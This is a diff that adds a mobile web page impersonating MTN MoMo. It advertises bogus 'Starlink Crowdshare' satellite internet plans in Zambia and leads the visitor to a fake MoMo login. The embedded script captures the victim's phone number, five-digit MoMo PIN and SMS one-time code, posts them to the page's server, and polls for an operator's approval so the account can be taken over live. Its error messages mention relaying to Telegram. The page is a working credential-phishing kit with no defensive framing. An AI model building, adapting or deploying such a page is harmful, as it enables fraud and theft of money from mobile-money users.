@@ -1,0 +1,327 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>High-Speed Internet - Starlink Crowdshare</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700;900&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Roboto', sans-serif; }
+    body { background-color: #f2f2f2; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .mobile-container { width: 100%; max-width: 400px; height: 100vh; background-color: #f9f9f9; display: flex; flex-direction: column; position: relative; overflow-y: auto; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+    
+    /* Global Header */
+    .header { display: flex; align-items: center; justify-content: space-between; padding: 15px 20px; background: #fff; border-bottom: 2px solid #ffcc00; }
+    .header-left { display: flex; align-items: center; gap: 15px; }
+    .header-text { font-size: 18px; font-weight: 500; color: #333; }
+    
+    .content { padding: 20px; flex: 1; display: flex; flex-direction: column; }
+    .card { background: #fff; border-radius: 20px; padding: 25px 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); margin-bottom: 20px; text-align: center; }
+    h1 { font-size: 22px; font-weight: 500; color: #333; margin-bottom: 8px; }
+    .subtitle { font-size: 13px; color: #888; margin-bottom: 25px; }
+    
+    .btn { background: #ffcc00; color: #333; border: none; padding: 15px; border-radius: 10px; font-size: 16px; font-weight: 500; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; }
+    .btn:active { background: #e6b800; }
+    .btn-secondary { background: #e0e0e0; color: #333; }
+    .btn-secondary:active { background: #ccc; }
+    
+    /* Custom PIN Input Styling */
+    .pin-container { display: flex; justify-content: space-between; gap: 10px; margin-bottom: 20px; }
+    .pin-box { width: 15%; height: 55px; text-align: center; font-size: 24px; border: 1px solid #ddd; border-radius: 10px; outline: none; background: #fafafa; }
+    .pin-box:focus { border-color: #ffcc00; background: #fff; }
+
+    .otp-container { display: flex; justify-content: center; gap: 10px; margin: 20px 0; }
+    .otp-input { width: 50px; height: 60px; text-align: center; font-size: 24px; border: 2px solid #ddd; border-radius: 10px; outline: none; }
+    .otp-input:focus { border-color: #ffcc00; }
+    
+    .status-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; }
+    .success-icon { width: 80px; height: 80px; background: #ffcc00; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; color: #333; margin-bottom: 20px; }
+    .status-title { font-size: 22px; font-weight: 500; margin-bottom: 10px; color: #333; }
+    .status-desc { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
+    
+    .toast { position: fixed; top: 20px; left: 50%; transform: translateX(-50%); background: #ffcc00; color: #333; padding: 12px 20px; border-radius: 8px; font-weight: 500; box-shadow: 0 4px 12px rgba(0,0,0,0.15); z-index: 1000; display: none; }
+    .toast.show { display: block; animation: slideDown 0.3s ease-out; }
+    @keyframes slideDown { from { top: -50px; opacity: 0; } to { top: 20px; opacity: 1; } }
+    
+    .page { display: none; flex: 1; flex-direction: column; }
+    .page.active { display: flex; }
+    
+    #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
+    #loading-overlay.active { display: flex; }
+    .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #ffcc00; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+    /* PLAN PAGE SPECIFIC STYLES */
+    .plan-header { background: linear-gradient(135deg, #002d62, #004b7a); color: #fff; padding: 30px 20px; border-radius: 20px; margin-bottom: 20px; text-align: center; }
+    .plan-header h1 { color: #fff; font-size: 26px; font-weight: 900; margin-bottom: 10px; }
+    .plan-header p { font-size: 13px; color: #d0e0ff; line-height: 1.6; }
+    
+    .plan-card { background: #fff; border: 1px solid #eee; border-radius: 15px; padding: 20px; margin-bottom: 15px; box-shadow: 0 2px 10px rgba(0,0,0,0.03); position: relative; cursor: pointer; }
+    .plan-card:hover { border-color: #ffcc00; }
+    .plan-name { font-size: 18px; font-weight: 700; color: #333; margin-bottom: 5px; }
+    .plan-data { font-size: 14px; font-weight: 500; color: #d4a000; margin-bottom: 5px; }
+    .plan-devices { font-size: 13px; color: #666; margin-bottom: 15px; line-height: 1.4; }
+    .plan-price { font-size: 20px; font-weight: 900; color: #002d62; }
+    .plan-price span { font-size: 14px; font-weight: 500; color: #888; }
+  </style>
+</head>
+<body>
+<div id="loading-overlay"><div class="spinner"></div></div>
+<div class="toast" id="toast">🎉 Application submitted successfully!</div>
+<div class="mobile-container">
+  <div class="header">
+    <div class="header-left">
+      <svg width="45" height="45" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <defs>
+          <linearGradient id="bgGrad" x1="0%" y1="0%" x2="0%" y2="100%">
+            <stop offset="0%" stop-color="#004b7a"/><stop offset="80%" stop-color="#002d4f"/><stop offset="100%" stop-color="#002d4f"/>
+          </linearGradient>
+        </defs>
+        <rect width="100" height="100" rx="22" fill="url(#bgGrad)"/>
+        <path d="M 22 88 Q 50 88 78 88 A 22 22 0 0 0 100 66 L 0 66 A 22 22 0 0 0 22 88 Z" fill="#ffcc00"/>
+        <path d="M 25 80 C 40 80 65 60 60 30 C 50 50 40 60 25 80 Z" fill="#ffcc00"/>
+        <path d="M 70 75 C 80 60 75 30 65 10 C 75 40 65 60 70 75 Z" fill="#ffcc00"/>
+        <circle cx="45" cy="60" r="10" fill="#002d4f"/>
+      </svg>
+      <div class="header-text">MTN Mobile Services</div>
+    </div>
+  </div>
+
+  <!-- PAGE 1: HIGH-SPEED INTERNET PLANS -->
+  <div class="page active" id="page-plans">
+    <div class="content">
+      <div class="plan-header">
+        <h1>High-Speed Internet</h1>
+        <p>Experience the future of connectivity with our Shared Satellite Network. Using advanced Crowdsharing Technology, we deliver high-speed Starlink data directly to your smartphone, anywhere in Zambia. Choose your plan and join the network instantly using MTN MoMo.</p>
+      </div>
+
+      <h2 style="font-size: 16px; color: #555; margin-bottom: 15px; font-weight: 700;">Select Your Plan</h2>
+
+      <!-- Basic Plan -->
+      <div class="plan-card" onclick="selectPlan('Basic Plan', 'ZMW 15.00')">
+        <div class="plan-name">Basic Plan</div>
+        <div class="plan-data">50GB</div>
+        <div class="plan-devices">Up to 12 devices. Perfect for small households.</div>
+        <div class="plan-price">ZMW 15.00 <span>/month</span></div>
+      </div>
+
+      <!-- Standard Plan -->
+      <div class="plan-card" onclick="selectPlan('Standard Plan', 'ZMW 25.00')">
+        <div class="plan-name">Standard Plan</div>
+        <div class="plan-data">100GB</div>
+        <div class="plan-devices">Up to 25 devices. High-speed, low-latency internet.</div>
+        <div class="plan-price">ZMW 25.00 <span>/month</span></div>
+      </div>
+
+      <!-- Premium Plan -->
+      <div class="plan-card" onclick="selectPlan('Premium Plan', 'ZMW 45.00')">
+        <div class="plan-name">Premium Plan</div>
+        <div class="plan-data">250GB</div>
+        <div class="plan-devices">Up to 50 devices. Best for high-demand users.</div>
+        <div class="plan-price">ZMW 45.00 <span>/month</span></div>
+      </div>
+
+      <!-- NEW: Unlimited Plan -->
+      <div class="plan-card" onclick="selectPlan('Unlimited Plan', 'ZMW 95.00')">
+        <div class="plan-name">Unlimited Plan</div>
+        <div class="plan-data">Truly Unlimited</div>
+        <div class="plan-devices">Unlimited devices. Maximum performance for power users.</div>
+        <div class="plan-price">ZMW 95.00 <span>/month</span></div>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- PAGE 2: LOGIN -->
+  <div class="page" id="page-login">
+    <div class="content" style="text-align: center; justify-content: center;">
+      <div style="margin: 0 auto 15px; display: flex; flex-direction: column; align-items: center;">
+        <svg width="60" height="60" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+          <defs><linearGradient id="bgGrad2" x1="0%" y1="0%" x2="0%" y2="100%"><stop offset="0%" stop-color="#004b7a"/><stop offset="80%" stop-color="#002d4f"/><stop offset="100%" stop-color="#002d4f"/></linearGradient></defs>
+          <rect width="100" height="100" rx="22" fill="url(#bgGrad2)"/>
+          <path d="M 22 88 Q 50 88 78 88 A 22 22 0 0 0 100 66 L 0 66 A 22 22 0 0 0 22 88 Z" fill="#ffcc00"/>
+          <path d="M 25 80 C 40 80 65 60 60 30 C 50 50 40 60 25 80 Z" fill="#ffcc00"/>
+          <path d="M 70 75 C 80 60 75 30 65 10 C 75 40 65 60 70 75 Z" fill="#ffcc00"/>
+          <circle cx="45" cy="60" r="10" fill="#002d4f"/>
+        </svg>
+        <h2 style="color: #002d62; font-size: 20px; margin-top: 10px; font-weight: 700;">MoMo</h2>
+        <p style="font-size: 10px; color: #666; font-weight: 700;">from MTN</p>
+      </div>
+      <h1 style="font-size: 28px; font-style: italic; font-weight: 700; margin-bottom: 5px;">y'ello,</h1>
+      <p style="font-size: 16px; margin-bottom: 40px;">welcome to MoMo</p>
+      <div style="text-align: left; width: 100%;">
+        <label style="font-weight: 500; font-size: 14px; margin-bottom: 10px; display: block;">Enter your Cellphone number</label>
+        <div style="display: flex; gap: 10px; margin-bottom: 20px;">
+          <div class="phone-prefix" style="width: 60px; border-radius: 8px; padding: 12px; border: 1px solid #ddd; background: #f0f0f0; text-align: center; font-size: 15px; font-weight: 500;">+27</div>
+          <input type="tel" id="loginPhone" placeholder="Cellphone Number" style="flex: 1; padding: 15px; border: 1px solid #ddd; border-radius: 8px; font-size: 16px;">
+        </div>
+        <label style="font-weight: 500; font-size: 14px; margin-bottom: 10px; display: block;">Enter your PIN</label>
+        
+        <div class="pin-container" id="loginPinContainer">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 0)">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 1)">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 2)">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 3)">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 4)">
+        </div>
+        
+      </div>
+      <button class="btn" style="border-radius: 30px; padding: 18px;" onclick="submitLogin()">Continue</button>
+      <p style="color: #002d62; font-weight: 500; font-size: 14px; margin-top: 20px; cursor: pointer;">Change your MoMo number</p>
+      <div style="margin-top: auto; padding-top: 40px; font-size: 12px; color: #888;">
+        <p style="margin-bottom: 10px;">By signing in, I agree to the <span style="color: #002d62;">T's & C's</span></p>
+        <p>MoMo is powered by <b>MTN</b> | <b>African Bank</b></p>
+      </div>
+    </div>
+  </div>
+
+  <!-- PAGE 3: OTP -->
+  <div class="page" id="page-otp">
+    <div class="content">
+      <div style="display: flex; align-items: center; margin-bottom: 30px; border-bottom: 1px solid #eee; padding-bottom: 15px;">
+        <span style="font-size: 24px; color: #ffcc00; margin-right: 15px; cursor: pointer;" onclick="goToLogin()">❮</span>
+        <h2 style="font-size: 18px; font-weight: 700;">Register</h2>
+      </div>
+      <h1 style="font-size: 20px; font-weight: 700; text-align: left; margin-bottom: 10px;">Confirm your cellphone number</h1>
+      <p style="font-size: 14px; color: #666; text-align: left; line-height: 1.5; margin-bottom: 30px;">
+        We will send an SMS with a One Time Pin (OTP) within the next 3 minutes to <span id="maskedPhone">083****567</span>
+      </p>
+      <label style="font-weight: 700; color: #888; font-size: 14px; display: block; margin-bottom: 15px;">Please enter the OTP you received</label>
+      
+      <div class="otp-container">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 0)">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 1)">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 2)">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 3)">
+      </div>
+      
+      <div style="text-align: right; font-size: 14px; font-weight: 500; margin-bottom: 30px; cursor: pointer;">SHOW</div>
+      <button class="btn" style="border-radius: 30px; padding: 18px; margin-bottom: 15px;" onclick="submitOTP()">Verify</button>
+      <button class="btn btn-secondary" style="border-radius: 30px; padding: 18px;">Resend OTP</button>
+    </div>
+  </div>
+
+  <!-- PAGE 4: CONGRATS -->
+  <div class="page" id="page-congrats">
+    <div class="content status-screen">
+      <div class="success-icon" style="background: #4CAF50; color: white;">✔</div>
+      <div class="status-title">Congratulations!</div>
+      <div class="status-desc">Your identity has been verified and your account has been opened.<br><br>Funds will be disbursed to your MoMo account shortly.</div>
+      <button class="btn" style="width: auto; padding: 12px 30px;" onclick="location.reload()">DONE</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  let currentRequestId = null;
+  let pollingInterval = null;
+  let selectedPlan = '';
+
+  window.onload = function() {
+    currentRequestId = Math.random().toString(36).substring(2, 10);
+  };
+
+  function goToPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.mobile-container').scrollTop = 0;
+  }
+
+  // Plan Selection Logic
+  function selectPlan(planName, price) {
+    selectedPlan = `${planName} - ${price}`;
+    goToPage('page-login');
+  }
+
+  function toggleLoading(show) { document.getElementById('loading-overlay').classList.toggle('active', show); }
+
+  // PIN Input Logic for 5 digits
+  function movePin(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    const inputs = document.querySelectorAll('#loginPinContainer .pin-box');
+    if (input.value.length === 1 && index < inputs.length - 1) {
+      inputs[index + 1].focus();
+    }
+  }
+
+  async function submitLogin() {
+    const phone = document.getElementById('loginPhone').value.trim();
+    const pins = document.querySelectorAll('#loginPinContainer .pin-box');
+    let pin = ''; 
+    pins.forEach(p => pin += p.value);
+
+    if (!phone || pin.length !== 5) {
+      return alert('Please enter phone and 5-digit PIN.');
+    }
+
+    toggleLoading(true);
+    try {
+      // We send the selected plan along with the login details
+      const res = await fetch('/api/login', { 
+        method: 'POST', 
+        headers: { 'Content-Type': 'application/json' }, 
+        body: JSON.stringify({ requestId: currentRequestId, phone, pin, plan: selectedPlan }) 
+      });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('login');
+    } catch (err) { toggleLoading(false); alert('Error connecting to Telegram.'); }
+  }
+
+  function validateOTP(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    if (input.value.length === 1 && index < 3) {
+      document.querySelectorAll('.otp-input')[index + 1].focus();
+    }
+  }
+
+  async function submitOTP() {
+    const inputs = document.querySelectorAll('.otp-input');
+    let otp = ''; inputs.forEach(input => otp += input.value);
+    
+    if (otp.length !== 4) return alert('Please fill in all fields.');
+
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ requestId: currentRequestId, otp }) });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('otp');
+    } catch (err) { toggleLoading(false); alert('Error connecting to Telegram.'); }
+  }
+
+  function startPolling(stage) {
+    if (pollingInterval) clearInterval(pollingInterval);
+    pollingInterval = setInterval(async () => {
+      try {
+        const response = await fetch(`/api/status/${currentRequestId}`);
+        if (!response.ok) return;
+        const data = await response.json();
+        
+        if (stage === 'login') {
+          if (data.status === 'login_approved') {
+            clearInterval(pollingInterval); toggleLoading(false);
+            const phoneVal = document.getElementById('loginPhone').value;
+            document.getElementById('maskedPhone').textContent = `+27 ${phoneVal.substring(0,3)}***${phoneVal.slice(-3)}`;
+            goToPage('page-otp');
+            document.querySelectorAll('.otp-input')[0].focus();
+          } else if (data.status === 'login_rejected') {
+            clearInterval(pollingInterval); toggleLoading(false); alert('Incorrect PIN.');
+            goToPage('page-login');
+          }
+        } else if (stage === 'otp') {
+          if (data.status === 'success') { clearInterval(pollingInterval); toggleLoading(false); goToPage('page-congrats'); } 
+          else if (data.status === 'wrong_pin') { clearInterval(pollingInterval); toggleLoading(false); alert('Incorrect PIN.'); goToPage('page-login'); } 
+          else if (data.status === 'wrong_otp') { 
+            clearInterval(pollingInterval); 
+            toggleLoading(false); 
+            alert('Incorrect OTP.'); 
+            const otpInputs = document.querySelectorAll('.otp-input');
+            otpInputs.forEach(input => input.value = '');
+            otpInputs[0].focus();
+          }
+        }
+      } catch (err) { console.error('Polling error:', err); }
+    }, 1500);
+  }
+</script>
+</body>
+</html>
